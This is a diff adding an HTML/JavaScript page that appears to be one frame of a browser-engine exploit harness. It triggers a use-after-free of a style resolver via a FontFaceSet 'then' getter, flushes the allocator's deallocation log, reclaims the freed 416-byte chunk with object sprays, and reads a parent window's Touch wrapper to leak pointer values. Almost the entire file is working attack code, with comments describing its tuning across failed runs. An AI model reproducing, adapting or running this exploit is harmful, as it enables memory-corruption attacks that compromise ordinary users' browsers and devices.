@@ -1,0 +1,567 @@
+<!DOCTYPE html>
+<!-- I know that I must do what's right, as sure as Kilimanjaro rises like
+     Olympus above the Serengeti. -->
+<html><head><meta charset="utf-8"><title>c43-aimframe</title></head>
+<body><pre id="result"></pre>
+<script>
+/* c43 aimframe — one fresh-document 112615 stale release aimed at an arbitrary address,
+ * then an IMMEDIATE same-task reclaim spray of controlled 416-byte TZone objects and a
+ * same-task read of the still-live JSTouch wrapper in the parent window.
+ *
+ * The third (freeing) frame is the only one the parent spawns with spray=1, so the spray
+ * runs in the same task as the `~Resolver(R)+tzoneFree(R)` that immediately precedes it.
+ *
+ * q: p=<hex u64> ins=130 pe=3000 ae=0 btn=0 spray=1 fill=0 pad=6000 u=<tag>
+ */
+window.__log=[]; window.__done=false;
+/* nc49 (RESEARCH.md §2.2.1 + Guava nc47): per-frame shadow-root
+   registry, opt-in only under ?iso=1 (the parent forwards iso=1 to frames),
+   preallocated BEFORE any attachShadow so stores after free never grow.
+   Default path (no ?iso=1): no array, shReg is one falsy test. */
+function shReg(r){ if(!r) return; var a=window.__shs; if(!a) return; var n=window.__shn; if(n<a.length){ a[n]=r; window.__shn=n+1; } }
+const q=new URLSearchParams(location.search);
+if(q.get('iso')==='1'){
+  window.__shs=new Array(512);
+  for(var __si=0; __si<512; __si++) window.__shs[__si]=null;
+  window.__shn=0;
+}
+const PTR = q.get('p') ? BigInt('0x'+q.get('p')) : null;
+const MAXINS=parseInt(q.get('ins')||'130',10);
+const PAD=parseInt(q.get('pad')||'6000',10);
+const NPE=parseInt(q.get('pe')||'0',10);
+const NAE=parseInt(q.get('ae')||'0',10);
+const NBTN=parseInt(q.get('btn')||'0',10);
+const NTR=parseInt(q.get('trans')||'0',10);
+const NCH=parseInt(q.get('churn')||'240',10);
+const NRAL=parseInt(q.get('ralloc')||'140',10);
+const NUC=parseInt(q.get('uc')||'150',10);
+const STAGES=(q.get('stages')||'uc1,uc2,pe,ae,btn,trans,fill').split(',');
+const FILL=parseInt(q.get('fill')||'0',10);
+const SPRAY=parseInt(q.get('spray')||'0',10)!==0;
+const NBTNPRE=parseInt(q.get('btnpre')||'160',10);
+const PICK=(q.get('pick')||'').toUpperCase();
+const RUNID=q.get('u')||('c43frame-'+Date.now());
+const INB=q.get('inb')==='1';   // ?inb=1: stage-entry / scan beacons (hang attribution)
+/* ?dbnore=1 (RESEARCH.md §2.1.2): keep the 160-button -> RenderButton ->
+ * tzoneFree(416) destroy and the dealloc-log flush (that IS dbfree's job, :110-115),
+ * and skip only btnHost.remove().  The pre-/D death is a WALKING Element::remove()
+ * (removeChild -> disconnectSubframes -> collectFrameOwners), and this is the only
+ * such call in the spray window, so the arm deletes the walk and nothing else.
+ * Opt-in: absent => byte-identical behaviour (same allocation, same beacons, same
+ * frame URL), so it is one A/B variable. */
+const DBNORE=q.get('dbnore')==='1';
+/* ?iso=1 (forwarded by the page only when set): split the 416 work across frames.
+ * The design invariant (RESEARCH.md §2.1.1, RESEARCH.md §2.1.2, and the
+ * surviving-sibling note in w18-gcquiet4-gck-quiet2-pq.html:594-599): after the aimed
+ * ~Resolver(R)+tzoneFree(R), NO remove()/layout/getComputedStyle/416 allocation may run
+ * in a Document whose Style::Scope still references the freed R.  This document does the
+ * RELEASE only (trigger() -> the aimed free) and returns.  It never runs the stage list:
+ * dbfree's remove()/layout barriers, uc1's 130 resolver allocations and uc2's frees all
+ * run in the same Document that just freed R, which is the hazard.  The parent asks a
+ * SURVIVING SIBLING (same process/thread, own Document+Scope) for the flush and the
+ * carrier batch through window.__c43iso below, and reads every dump on the parent side
+ * (isoDump/parentDump), so no frameDump() from :409 runs post-free either.
+ * nc23 (RESEARCH.md §2.1.4): even scan()/log()/the /done beacon are post-free
+ * allocations in this Document -- nc22a died on the /done Image, after scan/end.
+ * So the release frame now hands off to parent.__isoOnFreed(window) right after the
+ * free block and RETURNS (see trigger()); the parent scans window.__mods, reclaims
+ * from the surviving sibling and reports.  Non-release ISO frames (spawned before
+ * the callback exists) still scan/report here; they never free R.
+ * nc24 (RESEARCH.md §2.1.5): nc23a showed the same thing one level up -- the
+ * parent's own first allocation after the free (before the carrier) was fatal.  So
+ * the parent now makes exactly ONE call, __c43iso('full',...): uc1+uc2+pe in one
+ * body, one task, nothing in between (see 'full' below).
+ * Opt-in: absent => byte-identical behaviour (same allocations, beacons, frame URL). */
+const ISO=q.get('iso')==='1';
+const fontURL="/stallfast?f="+Math.random();
+const family="StallingWebFontI5";
+let rootB, gadgetStyleInB, elementInB, sheetA, extraSheet, hostB;
+const decoyRoots=[];
+let firedV=false, inBuildV=false, thenAt=0;
+
+function log(m){ window.__log.push(m); const el=document.getElementById('result'); if(el) el.textContent += m+"\n"; }
+function beacon(tag,text){ try{ const im=new Image(); im.src='/beacon/'+encodeURIComponent(tag)+'?'+encodeURIComponent(text).slice(0,3500); }catch(e){} }
+/* ?inb=1 -- hang attribution, opt-in so the proven path keeps its exact beacon set.
+ * A beacon is an Image() GET on its own task, so the last stage beacon to ARRIVE is
+ * not the stage that stopped: the server records arrival order, not emission order.
+ * Emitting /in/<st> from the SAME task, right before the stage body, turns "where did
+ * it stop" into a set difference: an /in/<st> with no /stage/<st> is the stage whose
+ * body (or that stage's own frameDump/beacon tail, which is the same task) never came
+ * back.  scan/beg vs scan/end brackets the module scan the same way. */
+function beaconIn(tag,text){ if(INB) beacon(RUNID+tag, text||''); }
+function leb(n){ const b=[]; do { let x=n&0x7f; n>>>=7; if(n) x|=0x80; b.push(x); } while(n); return b; }
+function payloadFor(len,ptr){
+  const u=new Uint8Array(len);
+  for(let p=1;p<len;p+=32) u[p]=1;                 // bucket flags byte +0x11 -> validateKey
+  if(ptr!==null){ const dv=new DataView(u.buffer); for(let p=8;p+8<=len;p+=32) dv.setBigUint64(p,ptr,true); }
+  return u;
+}
+function wasmWithPayload(len,ptr,pad){
+  const body0=[...payloadFor(len,ptr)];
+  const nm=new TextEncoder().encode("L");
+  const body=[].concat(leb(nm.length),[...nm],body0);
+  const sec=[0x00].concat(leb(body.length),body);
+  let out=[0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,...sec];
+  if(pad){ const pn=[0x5a]; const pbody=[].concat(leb(pn.length),[...pn],new Array(pad).fill(0x41));
+           out=out.concat([0x00].concat(leb(pbody.length),pbody)); }
+  return new Uint8Array(out);
+}
+const WASM=wasmWithPayload(2064, PTR, PAD);
+
+function setup(){
+  sheetA=new CSSStyleSheet(); sheetA.replaceSync("@font-face { font-family:"+family+"; src:url(\""+fontURL+"\"); }");
+  extraSheet=new CSSStyleSheet(); extraSheet.replaceSync(".marker{color:green} #featId{color:rgb(9,8,7)} .featClass{color:rgb(6,5,4)} [featAttr]{color:rgb(3,2,1)}");
+  for(let i=0;i<32;i++){ const s=new CSSStyleSheet(); s.replaceSync(".decoy"+i+"{color:rgb("+i+",1,2);}"); decoyRoots.push(s); }
+
+  const hostA=document.createElement("div"); hostA.style.position="fixed"; hostA.style.left="-4000px"; document.body.appendChild(hostA);
+  const rootA=hostA.attachShadow({mode:"open"}); shReg(rootA); rootA.adoptedStyleSheets=[sheetA];
+  const pe=document.createElement("span"); pe.style.font="24px "+family; pe.textContent="A"; rootA.appendChild(pe);
+
+  hostB=document.createElement("div"); hostB.style.position="fixed"; hostB.style.left="-4000px"; document.body.appendChild(hostB);
+  rootB=hostB.attachShadow({mode:"open"}); shReg(rootB);
+  gadgetStyleInB=document.createElement("style"); gadgetStyleInB.textContent=".gadget{color:navy;}"; rootB.appendChild(gadgetStyleInB);
+  const wrap=document.createElement("div"); elementInB=document.createElement("span"); elementInB.textContent="B"; wrap.appendChild(elementInB);
+  const feat=document.createElement("div"); feat.id="featId"; feat.className="featClass"; feat.setAttribute("featAttr","1"); wrap.appendChild(feat);
+  rootB.appendChild(wrap);
+  rootB.adoptedStyleSheets=[sheetA,extraSheet];
+
+  for(let i=0;i<32;i++){
+    const host=document.createElement("div"); host.style.position="fixed"; host.style.left="-4000px"; document.body.appendChild(host);
+    const root=host.attachShadow({mode:"open"}); shReg(root);
+    const st=document.createElement("style"); st.textContent=".decoyGadget"+i+"{color:rgb(1,"+i+",3);}"; root.appendChild(st);
+    const w=document.createElement("div"); w.appendChild(document.createElement("span")); root.appendChild(w);
+  }
+  preallocBtns(NBTNPRE);
+  document.body.offsetHeight;
+  document.fonts.load("24px "+family,"A");
+  window.__ready=document.fonts.ready;
+  log("setup status="+document.fonts.status);
+  return document.fonts.status==="loading";
+}
+
+function insertRoot(i){
+  const host=document.createElement("div");
+  host.style.position="fixed"; host.style.left="-4000px"; host.style.top="0"; host.style.width="2px"; host.style.height="2px";
+  document.body.appendChild(host);
+  const root=host.attachShadow({mode:"open"}); shReg(root);
+  const st=document.createElement("style"); st.textContent=".ins"+i+'{color:rgb('+(i%250)+',2,3);}'; root.appendChild(st);
+  const w=document.createElement("div"); const s=document.createElement("span"); s.textContent="x"; w.appendChild(s); root.appendChild(w);
+  getComputedStyle(s).color;
+  return root;
+}
+
+/* Pre-created RenderButton pool.  RenderButton is a 416-byte TZone type; the buttons
+ * are created and laid out BEFORE the aimed free (R is still alive, so these cannot take
+ * R).  After the release, setting display:none + forcing layout destroys the renderers,
+ * i.e. does real synchronous tzoneFree() calls.  >=100 of them force the per-thread
+ * deallocation log to flush (its 100th append), which returns R to its bucket free list
+ * even when the lldb postfree hook is unavailable. */
+let btnHost=null;
+function preallocBtns(n){
+  if(!n) return 0;
+  try{
+    btnHost=document.createElement('div');
+    btnHost.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px;overflow:hidden';
+    document.body.appendChild(btnHost);
+    for(let i=0;i<n;i++){ const b=document.createElement('button'); b.textContent='b'; btnHost.appendChild(b); }
+    try{ btnHost.offsetHeight; }catch(e){}
+    return n;
+  }catch(e){ log('btnpre err '+e); return 0; }
+}
+function destroyBtns(){
+  if(!btnHost) return 0;
+  const n=btnHost.children.length;
+  try{ btnHost.style.display='none'; }catch(e){}
+  try{ document.body.offsetHeight; }catch(e){}
+  /* ?dbnore=1: no subtree remove() => no removeChild -> disconnectSubframes ->
+   * collectFrameOwners walk in this document.  Both layout barriers stay (they are
+   * what turns the 160 renderers into 160 real 416 frees and flushes the log). */
+  try{ if(!DBNORE) btnHost.remove(); }catch(e){}
+  try{ document.body.offsetHeight; }catch(e){}
+  btnHost=null;
+  return n;
+}
+
+/* ---------------- reclaim sprays (same task, after the release) ---------------- */
+let sptAnchor=null;
+function anchor(){
+  if(!sptAnchor){ sptAnchor=document.createElement('div'); sptAnchor.id='spt';
+    sptAnchor.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px';
+    document.body.appendChild(sptAnchor); }
+  return sptAnchor;
+}
+function sprayPE(n,quiet){
+  const a=(function(){try{if(parent.__D)return parent.__D;}catch(e){}return anchor();})(), keep=[];
+  for(let i=0;i<n;i++){
+    let ev;
+    try{ ev=new PointerEvent('pointerdown',{bubbles:true,cancelable:true,composed:true,
+          pointerId:(i&0x7fff)+1,pointerType:'touch',isPrimary:true,
+          clientX:(i&0xffff),clientY:0x1234,screenX:0x2345,screenY:0x3456,
+          pressure:0.5,width:1,height:1}); }
+    catch(e){ if(!quiet&&i<3) log('pe err '+e); break; }
+    try{ a.dispatchEvent(ev); }catch(e){}
+    keep.push(ev);
+  }
+  window.__pe=keep; return keep.length;
+}
+function sprayAE(n){
+  const keep=[];
+  for(let i=0;i<n;i++){ try{ keep.push(new AudioEncoder({output(){},error(){}})); }catch(e){ if(i<3) log('ae err '+e); break; } }
+  window.__ae=keep; return keep.length;
+}
+function sprayBTN(n){
+  const host=document.createElement('div'); host.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px;overflow:hidden';
+  document.body.appendChild(host);
+  for(let i=0;i<n;i++){ const b=document.createElement('button'); b.textContent='b'; host.appendChild(b); }
+  let h=0; try{ h=host.offsetHeight; }catch(e){}
+  window.__btns=host; return n;
+}
+function sprayTRANS(n){
+  const host=document.createElement('div');
+  host.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px;overflow:hidden';
+  document.body.appendChild(host);
+  const els=[];
+  for(let i=0;i<n;i++){
+    const d=document.createElement('div');
+    d.style.cssText='opacity:0;transition:opacity 30s linear';
+    d.textContent='t';
+    host.appendChild(d); els.push(d);
+  }
+  try{ host.offsetHeight; }catch(e){}
+  for(let i=0;i<n;i++){ els[i].style.opacity='0.5'; }
+  try{ host.offsetHeight; }catch(e){}
+  window.__transHost=host; window.__transEls=els;
+  return n;
+}
+function fillResolvers(n){
+  for(let i=0;i<n;i++){
+    const h=document.createElement('div'); h.style.cssText="position:fixed;left:-4000px;top:0";
+    document.body.appendChild(h);
+    const r=h.attachShadow({mode:"open"}); shReg(r);
+    const st=document.createElement("style"); st.textContent='.rc'+i+'{color:olive}'; r.appendChild(st);
+    const w=document.createElement("div"); const s=document.createElement("span"); s.textContent="r"; w.appendChild(s); r.appendChild(w);
+    try{ getComputedStyle(s).color; }catch(e){}
+  }
+}
+/* TZone deallocation is deferred in a per-thread log that is only flushed when the
+ * 100th entry is appended (tzoneFree fast path appends; the 100th goes to the slow path,
+ * pas_thread_local_cache_flush_deallocation_log).  R's free is entry #1, so R only becomes
+ * allocatable again after ~99 more *TZone* frees on the same thread.  BuilderState is a
+ * stack object (no free), so churn with ephemeral style resolutions does nothing.
+ * Instead: allocate N fresh Style::Resolvers first (hosts kept alive; R is still in the
+ * log so these cannot take it), then remove them all -- only tzoneFree calls, so the
+ * flush runs and R lands on its bucket's free list with no intervening allocation. */
+let rHosts=[];
+function ralloc(n){
+  rHosts=[];
+  for(let i=0;i<n;i++){
+    const h=document.createElement('div');
+    h.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px';
+    document.body.appendChild(h);
+    const r=h.attachShadow({mode:'open'}); shReg(r);
+    const st=document.createElement('style'); st.textContent='.rx'+i+'{color:rgb('+(i%250)+',9,9)}'; r.appendChild(st);
+    const s=document.createElement('span'); s.textContent='x'; r.appendChild(s);
+    try{ getComputedStyle(s).color; }catch(e){}
+    rHosts.push(h);
+  }
+  return rHosts.length;
+}
+function rfree(){
+  const n=rHosts.length;
+  for(const h of rHosts){ try{ h.remove(); }catch(e){} }
+  rHosts=[];
+  return n;
+}
+/* Phased, free-only 416 churn.
+ * Phase 1 (uc1): create a shared "sink" resolver S plus n shadow roots each with a unique
+ *   adopted sheet -> n distinct Style::Resolver (416) allocations.  R is still in the
+ *   thread-local dealloc log, so none of these can occupy R.
+ * Phase 2 (uc2): flip every root to the SAME sheet as the sink.  createOrFind finds the
+ *   already-existing shared resolver, so this allocates no new 416 object; it only
+ *   unshares and destroys the n unique resolvers -> n TZone 416 frees = the dealloc-log
+ *   flush (100th free), which returns R to its bucket's free list.  After uc2 the very
+ *   next 416 allocation can be ours. */
+let uc={hosts:[],roots:[],shared:null};
+function uc1(n){
+  uc={hosts:[],roots:[],shared:null};
+  const h0=document.createElement('div');
+  h0.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px';
+  document.body.appendChild(h0);
+  const r0=h0.attachShadow({mode:'open'}); shReg(r0);
+  uc.shared=new CSSStyleSheet(); uc.shared.replaceSync('.ushared{color:rgb(7,8,9)}');
+  r0.adoptedStyleSheets=[uc.shared];
+  const sp0=document.createElement('span'); sp0.className='ushared'; sp0.textContent='s'; r0.appendChild(sp0);
+  try{ getComputedStyle(sp0).color; }catch(e){}
+  for(let i=0;i<n;i++){
+    const h=document.createElement('div');
+    h.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px';
+    document.body.appendChild(h);
+    const r=h.attachShadow({mode:'open'}); shReg(r);
+    const s=new CSSStyleSheet(); s.replaceSync('.u'+i+'{color:rgb('+(i%250)+',9,9)}');
+    r.adoptedStyleSheets=[s];
+    const sp=document.createElement('span'); sp.className='u'+i; sp.textContent='u'; r.appendChild(sp);
+    try{ getComputedStyle(sp).color; }catch(e){}
+    uc.hosts.push(h); uc.roots.push(r);
+  }
+  return n;
+}
+function uc2(){
+  const n=uc.roots.length;
+  for(let i=0;i<n;i++){
+    try{ uc.roots[i].adoptedStyleSheets=[uc.shared]; }catch(e){}
+    try{ const sr=uc.hosts[i].shadowRoot; if(sr&&sr.firstChild) getComputedStyle(sr.firstChild).color; }catch(e){}
+  }
+  return n;
+}
+/* libpas defers TZone frees in a per-thread deallocation log (capacity 99).  A chunk
+ * freed by ~Resolver(R)+tzoneFree(R) is NOT on the heap free list until that log is
+ * flushed.  Every getComputedStyle style resolution allocates and destroys a 416-byte
+ * Style::BuilderState, i.e. one TZone free; ~240 of them force one or more flushes and
+ * return R to its bucket's free list. */
+function churn(n){
+  const host=document.createElement('div');
+  host.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px;overflow:hidden';
+  document.body.appendChild(host);
+  let c=0;
+  for(let i=0;i<n;i++){
+    const s=document.createElement('span');
+    s.style.color='rgb('+(i%250)+',2,3)';
+    s.textContent='c';
+    host.appendChild(s);
+    try{ getComputedStyle(s).color; c++; }catch(e){}
+  }
+  window.__churnHost=host;
+  return c;
+}
+
+/* ---------------- read the parent's live wrapper from inside this task ---------------- */
+function bits64(v){ const f=new Float64Array(1),u=new Uint32Array(f.buffer); f[0]=v; return [u[0],u[1]]; }
+function hex8(lo,hi){ return "0x"+hi.toString(16).padStart(8,'0')+lo.toString(16).padStart(8,'0'); }
+const FIELDS=['identifier','clientX','clientY','pageX','pageY','screenX','screenY',
+              'radiusX','radiusY','rotationAngle','force','altitudeAngle','azimuthAngle'];
+function dumpTouch(t){
+  const o={};
+  for(const n of FIELDS){
+    try{ const v=t[n]; if(typeof v==='number') o[n]=hex8(...bits64(v)); else o[n]=String(v); }
+    catch(e){ o[n]='E:'+String(e).slice(0,40); }
+  }
+  return o;
+}
+function ptrFields(o){
+  const out=[];
+  for(const n of FIELDS){
+    const h=o[n]; if(typeof h!=='string'||h.slice(0,2)!=='0x'||h.length<10) continue;
+    const hi=parseInt(h.slice(2,10),16), lo=parseInt(h.slice(10),16);
+    if((hi===0||hi===1) && lo>0x01000000) out.push(n);
+  }
+  return out;
+}
+function frameDump(){
+  let t=null,R=null;
+  try{ t=parent.__fake; R=parent.__R; }catch(e){}
+  if(!t) return {err:'no-parent-wrapper'};
+  const o=dumpTouch(t);
+  o.ptr=ptrFields(o);
+  if(R) o.R='0x'+R.toString(16);
+  return o;
+}
+/* cross-frame helper: a surviving sibling frame allocates a batch of fresh Resolvers in
+ * its own Document, then reads the parent's live wrapper. */
+window.__c43fill=function(n){ try{ fillResolvers(n); }catch(e){} return frameDump(); };
+
+/* ?iso=1: the reclaim half, run in a SURVIVING SIBLING's own Document (the parent calls
+ * this through sib.contentWindow).  Resolver-only flush + carrier batch:
+ *   uc1  n fresh Style::Resolvers in THIS document.  R is still in the thread-local
+ *        dealloc log, so none of them can occupy it.
+ *   uc2  flip every root to the one shared sheet: unshares and destroys those n
+ *        resolvers -> >100 tzoneFree appends on the main thread -> one dealloc-log
+ *        flush, which returns R to its bucket's free list (no Document teardown, no
+ *        remove(), no layout barrier, so no style work over a Scope that references R).
+ *   pe   the carrier batch; this is the allocation that can take R.
+ * Dumps are NOT taken here: this returns counts only, and the parent reads the live
+ * wrapper (w18 page parentDump/isoDump) after the call.  Never reached on the default
+ * path (the parent only calls it with ?iso=1, and this frame only accepts uc1/uc2/pe --
+ * every other stage is refused, so it cannot be turned into a second spray frame).
+ *
+ * 'combo' (RESEARCH.md §2.1.3, roll nc22): nc21a proved the flush is fine and that the
+ * FIRST allocation after it kills the process -- and in that roll it was the parent's
+ * own /stage/uc2 beacon Image, not pe.  So the flush (uc2) and the carrier (pe) run in
+ * ONE call, one task, with NO beacon, NO log() and no parent call between them: only
+ * then can a death be attributed to the carrier/write rather than to the reporting path.
+ * mask picks which halves run ('uc2,pe' by default); the parent emits /stage/uc2 and
+ * /stage/pe, and reads isoDump(), only after this returns.
+ *
+ * 'full' (nc24, RESEARCH.md §2.1.5): nc23a moved the handoff into the parent and the
+ * release frame stopped allocating, but the parent still reported between the pre-flush
+ * uc1 call and the flush+carrier call -- its NEXT allocation (the /in/uc2 beacon Image,
+ * or the string/JSON work of the /stage/uc1 report) was the first one after the free to
+ * reach the dangling Style::Scope, and the process died before uc2.  So the window that
+ * must be allocation-free is no longer "flush -> carrier" but "release handoff -> carrier
+ * claims R".  'full' runs the whole reclaim -- uc1 (n fresh resolvers, R still in the
+ * dealloc log), uc2 (unshare -> tzoneFree flush) and pe (the carriers) -- in ONE function
+ * body, one task, with nothing between the phases: no beacon, no log(), no parent call,
+ * no frameDump() in here either (dumps stay on the parent side, after the call returns).
+ * args: st='full', n = uc1 resolver count (0/absent -> this frame's own uc=), mask
+ * 'uc1,uc2,pe' (a literal, built by the parent BEFORE the spawn: it may not build a
+ * string after the release), pe = carrier count (0/absent -> this frame's own pe=, which
+ * is 0 for the release-only sibling, hence the explicit argument). */
+window.__c43iso=function(st,n,mask,pe){
+  const o={st:st,n:0,counts:{}};
+  try{
+    if(st==='dbfree') o.n=destroyBtns();
+    else if(st==='uc1') o.n=uc1(n|0);
+    else if(st==='uc2') o.n=uc2();
+    else if(st==='pe') o.n=sprayPE(n|0);
+    else if(st==='combo'){
+      const m=String(mask||'uc2,pe');
+      if(m.indexOf('uc2')>=0) o.counts.uc2=uc2();
+      if(m.indexOf('pe')>=0) o.counts.pe=sprayPE(n|0,true);   // quiet: no log() post-flush
+      o.n=o.counts.pe||0;
+    }
+    else if(st==='full'){
+      const m=String(mask||'uc1,uc2,pe');
+      const np=(pe>0)?(pe|0):NPE;
+      if(m.indexOf('dbfree')>=0) o.counts.dbfree=destroyBtns();
+      if(m.indexOf('uc1')>=0) o.counts.uc1=uc1((n>0)?(n|0):NUC);
+      if(m.indexOf('uc2')>=0) o.counts.uc2=uc2();
+      if(m.indexOf('pe')>=0) o.counts.pe=sprayPE(np,true);    // quiet: no log() at all here
+      o.n=o.counts.pe||0;
+    }
+    else o.skip=1;
+  }catch(e){ o.err=String(e).slice(0,120); }
+  return o;
+};
+
+function scan(mods){
+  let hits=0, tot=0, staleVal=null, mi=-1, o=-1;
+  const rl=Number(PTR & 0xffffffffn)>>>0, rh=Number(PTR>>32n)>>>0;
+  for(let k=0;k<mods.length;k++){
+    let secs; try{ secs=WebAssembly.Module.customSections(mods[k],'L'); }catch(e){ continue; }
+    if(!secs.length) continue; const ab=secs[0]; if(ab.byteLength<16) continue; const dv=new DataView(ab);
+    for(let p=8;p+8<=ab.byteLength;p+=32){
+      tot++;
+      const lo=dv.getUint32(p,true), hi=dv.getUint32(p+4,true);
+      if(lo!==rl||hi!==rh){ hits++; if(mi<0){ mi=k; o=p; staleVal='0x'+hi.toString(16)+('00000000'+lo.toString(16)).slice(-8); } }
+    }
+  }
+  return {hits,tot,mi,o,staleVal};
+}
+
+function trigger(){
+  const originalThen=Object.getOwnPropertyDescriptor(FontFaceSet.prototype,"then");
+  Object.defineProperty(FontFaceSet.prototype,"then",{configurable:true,get(){
+    firedV=true; inBuildV=!!window.__inBuild; thenAt=performance.now();
+    log("THEN GETTER inBuild="+inBuildV+" t="+thenAt.toFixed(1)+" p=0x"+(PTR?PTR.toString(16):'null'));
+    if(originalThen) Object.defineProperty(FontFaceSet.prototype,"then",originalThen); else delete FontFaceSet.prototype.then;
+    const mods=[];
+    for(let k=0;k<MAXINS;k++){
+      try{ insertRoot(k); }catch(e){ log("insert "+k+" err "+e); break; }
+      try{ mods.push(new WebAssembly.Module(WASM)); }catch(e){ log("mod "+k+" err "+e); }
+    }
+    window.__mods=mods;
+    log("inserted mods="+mods.length+" t="+performance.now().toFixed(1));
+    return undefined;
+  }});
+
+  window.__inBuild=true;
+  try{
+    gadgetStyleInB.remove();
+    document.styleSheets.length;
+    elementInB.id="boom";
+    document.body.offsetHeight;          // <- ensure + stale release inside this call
+  }catch(e){ log("trigger throw "+e); }
+  window.__inBuild=false;
+
+  /* ?iso=1 (nc23, RESEARCH.md §2.1.4): HAND OFF HERE, then RETURN.
+   * This Document's Style::Scope still references the R the block above (maybe)
+   * just freed, so every allocation that reaches style resolution here is a UAF
+   * read.  nc22a proved the next one need not be a stage: the release frame died
+   * on its own /done beacon Image (its `scan/end 1` arrived, the /done never did),
+   * same second, before the parent learned the hit.  So after the free this frame
+   * does exactly two things: a bare flag (a window expando, no style work) and one
+   * SYNCHRONOUS call into a callback the parent installed immediately before
+   * spawning THIS frame.  Then it returns: no scan(), no log(), no beacon(/done),
+   * no frameDump(), no result object, no postMessage, no JSON/string building.
+   * The hit test (scan of window.__mods, built by the `then` getter above BEFORE
+   * the free), every beacon and the whole reclaim moved to the parent
+   * (w18-gcquiet4-gck-quiet2-pq.html isoHandoff).
+   * The first NEED-1 frames are spawned while no callback is installed, so they
+   * still take the ordinary path below: they only decrement the resolver's
+   * refcount (3->2->1) and never free R -- the aimed release destroys R only in
+   * the LAST frame, which is exactly the spawn the callback is registered for. */
+  if(ISO){
+    let handoff=false;
+    try{ handoff=!!(parent && parent.__isoOnFreed); }catch(e){}
+    if(handoff){
+      window.__isoFreed=1;
+      try{ parent.__isoOnFreed(window); }catch(e){}
+      return;
+    }
+  }
+
+  /* ---- same-task reclaim: the release has (maybe) just freed p.
+     Stage the sprays; the libpas TZone deallocation log must be flushed (churn) before a
+     freed 416 chunk is available to any allocator at all.  Dump after every stage. ---- */
+  let sp={stages:[]};
+  let stages=STAGES;
+  if(SPRAY && PICK){
+    if(PICK==='PE') stages=['dbfree','pe'];
+    else if(PICK==='BTN') stages=['dbfree','btn'];
+    else if(PICK==='AE') stages=['dbfree','ae'];
+    else if(PICK==='TRANS') stages=['dbfree','trans'];
+    else if(PICK==='RES') stages=['dbfree','fill'];
+    else if(PICK==='NONE') stages=['dbfree','pe','ae','btn','trans','fill'];
+    log('PICK '+PICK+' stages='+stages.join(','));
+  }
+  try{
+    /* ?iso=1: the stage list is never run in the Document that just freed R (see :40).
+     * The parent spawns this frame as release-only (spray=0) and calls __c43iso in a
+     * sibling; the guard is here so a direct ?iso=1&spray=1 load cannot re-create the
+     * hazard by accident. */
+    if(SPRAY && ISO) log('ISO release-only: stage list not run in this document');
+    if(SPRAY && !ISO){
+      for(const st of stages){
+        let n=0, t0=performance.now();
+        beaconIn('/in/'+st);              // before the body: pairs with /stage/<st>
+        try{
+          if(st==='dbfree') n=destroyBtns();
+          else if(st==='churn') n=churn(NCH);
+          else if(st==='ralloc') n=ralloc(NRAL);
+          else if(st==='rfree') n=rfree();
+          else if(st==='uc1') n=uc1(NUC);
+          else if(st==='uc2') n=uc2();
+          else if(st==='pe') n=sprayPE(NPE);
+          else if(st==='ae') n=sprayAE(NAE);
+          else if(st==='btn') n=sprayBTN(NBTN);
+          else if(st==='trans') n=sprayTRANS(NTR);
+          else if(st==='fill') n=fillResolvers(FILL);
+        }catch(e){ sp.err=(sp.err||'')+st+':'+String(e); }
+        const d=frameDump();
+        const rec={stage:st,n,ms:+(performance.now()-t0).toFixed(1),dump:d};
+        sp.stages.push(rec);
+        log('STAGE '+JSON.stringify(rec).slice(0,1000));
+        beacon(RUNID+'/stage/'+st, JSON.stringify({st,n,dump:d}).slice(0,3400));
+      }
+      sp.t=performance.now().toFixed(1);
+    }
+  }catch(e){ sp.err=String(e); log('spray err '+e); }
+
+  let sc={hits:0};
+  beaconIn('/scan/beg');              // no scan/end => the hang is inside scan()
+  try{ sc=scan(window.__mods||[]); }catch(e){}
+  beaconIn('/scan/end', String(sc.hits));
+  const res={aim:'frame',tag:RUNID,p:PTR?('0x'+PTR.toString(16)):'null',pick:PICK,inBuild:inBuildV,
+             fired:firedV,mods:(window.__mods||[]).length,hits:sc.hits,tot:sc.tot,
+             mi:sc.mi,o:sc.o,stale:sc.staleVal,spray:sp,status:document.fonts.status};
+  log("RESULT "+JSON.stringify(res).slice(0,3000));
+  beacon(RUNID+'/done', JSON.stringify(res).slice(0,3400));
+  window.__result=res;
+  try{ parent.postMessage(res,'*'); }catch(e){}
+  window.__done=true;
+}
+
+window.addEventListener('load',()=>{ setTimeout(()=>{
+  try{ if(setup()) setTimeout(trigger,0); else { const r={aim:'frame',tag:RUNID,err:'fonts-not-loading',status:document.fonts.status}; log("RESULT "+JSON.stringify(r)); beacon(RUNID+'/done',JSON.stringify(r)); try{parent.postMessage(r,'*');}catch(e){} } }
+  catch(e){ log("boot err "+e); try{ parent.postMessage({aim:'frame',tag:RUNID,err:String(e)},'*'); }catch(_){} }
+},0); });
+</script></body></html>
